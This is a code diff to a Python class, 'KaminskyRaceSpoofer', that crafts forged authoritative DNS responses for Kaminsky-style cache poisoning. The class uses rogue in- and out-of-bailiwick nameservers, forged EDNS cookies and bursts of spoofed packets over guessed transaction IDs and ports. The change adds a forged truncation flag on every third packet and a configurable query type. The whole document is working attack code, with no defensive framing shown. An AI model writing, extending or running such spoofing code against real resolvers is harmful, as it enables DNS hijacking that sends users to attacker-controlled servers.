@@ -61,6 +61,7 @@ class KaminskyRaceSpoofer:
         qtype: int = DnsRecordType.A,
         out_of_bailiwick: bool = False,
         forged_cookie: Optional[EdnsCookieOption] = None,
+        tc: bool = False,
     ) -> bytes:
         ns_target = self.rogue_ns_out_bailiwick if out_of_bailiwick else self.rogue_ns_in_bailiwick
         additionals: List[DnsResourceRecord] = [
@@ -79,6 +80,7 @@ class KaminskyRaceSpoofer:
             txid=txid & 0xFFFF,
             is_response=True,
             aa=True,
+            tc=tc,
             rd=True,
             rcode=DnsRcode.NOERROR,
             questions=[DnsQuestion(qname=qname, qtype=qtype, qclass=DnsClass.IN)],
@@ -114,6 +116,8 @@ class KaminskyRaceSpoofer:
         out_of_bailiwick: bool = False,
         include_forged_cookie: bool = False,
         oracle_exact_txid_and_port: Optional[int] = None,
+        qtype: int = DnsRecordType.A,
+        forged_tc: bool = False,
     ) -> List[Tuple[bytes, int]]:
         """
         Generates a burst of spoofed packets: [(wire_bytes, dest_port), ...].
@@ -140,8 +144,10 @@ class KaminskyRaceSpoofer:
             pkt = self.craft_poison_response(
                 qname=canonical_qname,
                 txid=txid,
+                qtype=qtype,
                 out_of_bailiwick=out_of_bailiwick,
                 forged_cookie=forged_cookie,
+                tc=(forged_tc and idx % 3 == 0),
             )
             packets.append((pkt, dport))
         return packets
